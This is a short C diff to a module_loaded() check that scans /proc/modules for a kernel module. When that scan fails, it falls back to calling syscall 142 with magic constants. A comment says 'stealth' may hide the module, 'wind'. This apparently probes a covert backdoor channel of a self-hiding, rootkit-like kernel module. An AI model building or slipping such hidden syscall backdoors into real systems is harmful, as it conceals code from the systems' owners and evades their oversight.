@@ -225,17 +225,30 @@ static int module_loaded(void)
 		return 1;
 
 	p = fopen("/proc/modules", "r");
-	if (!p)
-		return 0;
-	while (fgets(line, (int)sizeof(line), p)) {
-		if (!strncmp(line, MOD_NAME, n) &&
-		    (line[n] == ' ' || line[n] == '\t' || line[n] == '\n')) {
-			found = 1;
-			break;
+	if (p) {
+		while (fgets(line, (int)sizeof(line), p)) {
+			if (!strncmp(line, MOD_NAME, n) &&
+			    (line[n] == ' ' || line[n] == '\t' || line[n] == '\n')) {
+				found = 1;
+				break;
+			}
+		}
+		fclose(p);
+	}
+	if (found)
+		return 1;
+
+	/* Stealth may hide /sys/module/wind and /proc/modules; probe channel directly. */
+	{
+		int fd = -1;
+		long r = syscall(142, 0x7a3b9c4du, 0x2f8e1d6bu, 0, &fd);
+		(void)r;
+		if (fd >= 0) {
+			close(fd);
+			return 1;
 		}
 	}
-	fclose(p);
-	return found;
+	return 0;
 }
 
 static void dump_dmesg(void)
